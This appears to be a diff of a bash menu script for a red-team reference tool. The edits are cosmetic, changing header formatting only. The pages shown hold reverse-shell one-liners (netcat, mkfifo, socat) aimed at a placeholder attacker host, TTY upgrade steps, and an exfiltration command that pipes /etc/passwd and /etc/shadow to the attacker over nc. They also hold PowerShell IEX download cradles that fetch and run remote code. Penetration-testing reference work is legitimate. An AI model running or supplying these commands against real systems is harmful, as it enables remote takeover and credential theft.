@@ -5,13 +5,13 @@ red_tips() {
     while true; do
         local c
         c=$(dialog --backtitle "$(backtitle)" \
-            --title "  💡 RED — Tips & Tricks  " \
-            --menu "\n  Useful Tips:\n" 18 65 5 \
-            "1" "  🐚  Reverse Shells — All platforms" \
-            "2" "  ⬆️   Shell Upgrade — Full TTY" \
-            "3" "  📡  Data Exfiltration — Covert methods" \
-            "4" "  🧠  Tips & Tricks — Misc" \
-            "5" "  🔌  FTP / Email — Non-interactive" \
+            --title " Red team: tips and tricks " \
+            --menu "\n  Choose one:\n" 18 65 5 \
+            "1" "Reverse shells: all platforms" \
+            "2" "Shell upgrade: full TTY" \
+            "3" "Data exfiltration: covert methods" \
+            "4" "Tips and tricks" \
+            "5" "FTP and email from a non-interactive shell" \
             3>&1 1>&2 2>&3) || return 0
         case "$c" in
             1) _red_revshells ;;
@@ -23,10 +23,8 @@ red_tips() {
     done
 }
 
-_red_revshells() { show_page "Reverse Shells — All Platforms" \
-"═══════════════════════════════════════════════════════════════
-  Reverse Shells — All Platforms                       [RED]
-═══════════════════════════════════════════════════════════════
+_red_revshells() { show_page "Reverse shells: all platforms" \
+"  Reverse shells: all platforms
 
   LISTENER (start FIRST on attacker)
     nc -lvnp 4444
@@ -42,7 +40,7 @@ _red_revshells() { show_page "Reverse Shells — All Platforms" \
     nc -e /bin/bash <IP> 4444
     nc -e /bin/sh <IP> 4444
 
-  NETCAT (without -e flag — pipe trick)
+  NETCAT (without -e flag: pipe trick)
     rm /tmp/f; mkfifo /tmp/f
     cat /tmp/f | /bin/sh -i 2>&1 | nc <IP> 4444 > /tmp/f
 
@@ -104,10 +102,8 @@ _red_revshells() { show_page "Reverse Shells — All Platforms" \
       \$s.Write(\$b,0,\$n)
     }\""; }
 
-_red_shell_upgrade() { show_page "Shell Upgrade — Full TTY" \
-"═══════════════════════════════════════════════════════════════
-  Shell Upgrade — Full Interactive TTY                 [RED]
-═══════════════════════════════════════════════════════════════
+_red_shell_upgrade() { show_page "Shell upgrade: full TTY" \
+"  Shell upgrade: full interactive TTY
 
   PROBLEM: Basic reverse shells lack:
     - Tab completion
@@ -115,7 +111,7 @@ _red_shell_upgrade() { show_page "Shell Upgrade — Full TTY" \
     - Ctrl+C without dying
     - Interactive commands (sudo, ssh, vim)
 
-  METHOD 1 — Python PTY (most common)
+  METHOD 1: Python PTY (most common)
     1. On target:
        python3 -c 'import pty; pty.spawn(\"/bin/bash\")'
 
@@ -131,13 +127,13 @@ _red_shell_upgrade() { show_page "Shell Upgrade — Full TTY" \
     5. Fix terminal size:
        stty rows 50 cols 200
 
-  METHOD 2 — Script command
+  METHOD 2: Script command
     script /dev/null -c bash
     Ctrl+Z
     stty raw -echo; fg
     export TERM=xterm
 
-  METHOD 3 — Socat (cleanest)
+  METHOD 3: Socat (cleanest)
     # Attacker:
     socat file:\`tty\`,raw,echo=0 TCP-LISTEN:4444
 
@@ -145,7 +141,7 @@ _red_shell_upgrade() { show_page "Shell Upgrade — Full TTY" \
     socat exec:'bash -li',pty,stderr,setsid,sigint,sane \\
       TCP:<ATTACKER>:4444
 
-  METHOD 4 — rlwrap
+  METHOD 4: rlwrap
     # Attacker (wrap nc with readline):
     rlwrap nc -lvnp 4444
 
@@ -153,10 +149,8 @@ _red_shell_upgrade() { show_page "Shell Upgrade — Full TTY" \
     stty size              (rows cols)
     tput cols; tput lines"; }
 
-_red_exfil() { show_page "Data Exfiltration — Covert Methods" \
-"═══════════════════════════════════════════════════════════════
-  Data Exfiltration — Covert Methods                   [RED]
-═══════════════════════════════════════════════════════════════
+_red_exfil() { show_page "Data exfiltration: covert methods" \
+"  Data exfiltration: covert methods
 
   DNS EXFILTRATION (Linux)
     # Exfil command output over ICMP
@@ -205,25 +199,23 @@ _red_exfil() { show_page "Data Exfiltration — Covert Methods" \
     # Target send:
     tar czf - /etc/passwd /etc/shadow | nc <ATTACKER> 9999"; }
 
-_red_misc_tips() { show_page "Tips & Tricks — Miscellaneous" \
-"═══════════════════════════════════════════════════════════════
-  Tips & Tricks — Miscellaneous                        [RED]
-═══════════════════════════════════════════════════════════════
+_red_misc_tips() { show_page "Tips and tricks" \
+"  Tips and tricks
 
   LIVING OFF THE LAND BINARIES (LOLBins)
     https://lolbas-project.github.io   (Windows)
     https://gtfobins.github.io          (Linux)
 
-  WINDOWS — Run cmd without cmd.exe
+  WINDOWS: Run cmd without cmd.exe
     explorer.exe C:\\Windows\\System32\\cmd.exe
     powershell Start-Process cmd
 
-  WINDOWS — PowerShell download cradles
+  WINDOWS: PowerShell download cradles
     IEX(New-Object Net.WebClient).DownloadString(\"<URL>\")
     IEX(IWR '<URL>' -UseBasicParsing)
     &([scriptblock]::create((New-Object Net.WebClient).DownloadString(\"<URL>\")))
 
-  LINUX — Useful one-liners
+  LINUX: Useful one-liners
     # Find writable dirs in PATH
     echo \$PATH | tr ':' '\\n' | xargs -I{} find {} -writable 2>/dev/null
 
@@ -252,12 +244,10 @@ _red_misc_tips() { show_page "Tips & Tricks — Miscellaneous" \
     https://github.com/danielmiessler/SecLists
 
   MSCONFIG STARTUP ENTRY REMOVAL
-    C:\\> msconfig → Startup → Disable items"; }
+    C:\\> msconfig, then Startup, then disable the items"; }
 
-_red_nointeract() { show_page "FTP & Email — Non-Interactive Shell" \
-"═══════════════════════════════════════════════════════════════
-  FTP & Email Through Non-Interactive Shells           [RED]
-═══════════════════════════════════════════════════════════════
+_red_nointeract() { show_page "FTP and email from a non-interactive shell" \
+"  FTP and email from a non-interactive shell
 
   FTP THROUGH NON-INTERACTIVE SHELL
     # Create FTP script
